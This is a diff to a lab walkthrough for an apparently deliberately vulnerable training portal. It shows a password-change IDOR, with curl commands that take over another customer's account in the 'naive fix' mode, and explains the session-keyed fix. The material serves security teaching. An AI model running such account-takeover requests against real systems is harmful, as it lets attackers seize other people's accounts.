@@ -84,18 +84,24 @@ working.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`), sign in as Anna and open Account again. The
 form now asks for the **current password** too: someone decided that a password change must prove
-you know the old one. Send Erik's username with Anna's own current password, which she knows:
+you know the old one. Sign in as Anna and send the same request as before, without it:
 
 ```attacker-terminal
 curl -s -c ~/portal-naive.jar -o /dev/null -X POST http://portal:3000/v/horizontal-password/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
 ```
 
 ```attacker-terminal
+curl -s -b ~/portal-naive.jar -X POST http://portal:3000/v/horizontal-password/naive/account/password -d customer=erik.lund -d secret=taken-over-2 | grep -o 'Enter your current password\.'
+```
+
+"Enter your current password." Refused. Now send Erik's username with Anna's own current password,
+which she knows:
+
+```attacker-terminal
 curl -s -b ~/portal-naive.jar -X POST http://portal:3000/v/horizontal-password/naive/account/password -d customer=erik.lund -d current=midsommar-pole-7 -d secret=taken-over-2 | grep -o 'Your password has been changed\.'
 ```
 
-Without `current` the portal answers "Enter your current password." With Anna's, it changes Erik's
-password again:
+"Your password has been changed.": it changed Erik's password again. Sign in as him:
 
 ```attacker-terminal
 curl -s -c ~/erik-naive.jar -o /dev/null -X POST http://portal:3000/v/horizontal-password/naive/login -d customer=erik.lund -d secret=taken-over-2
@@ -109,8 +115,8 @@ curl -s -b ~/erik-naive.jar http://portal:3000/v/horizontal-password/naive/invoi
 
 **3. Fixed.** Switch to *Fixed* (press `3`) and send both requests again (with `fixed` in the
 addresses and a fresh sign-in). Without `current`: "Enter your current password." With Anna's: "Your
-password has been changed.", but it is **Anna's** password that changed, as she asked, and Erik
-still signs in with his own. The trace strip shows the update keyed on `id = $1` with customer 3,
+password has been changed.", but it is **Anna's** password that changed, as she asked, and this
+request leaves Erik's password as it was. The trace strip shows the update keyed on `id = $1` with customer 3,
 the session's; the `customer` field isn't read at all.
 
 ## Why
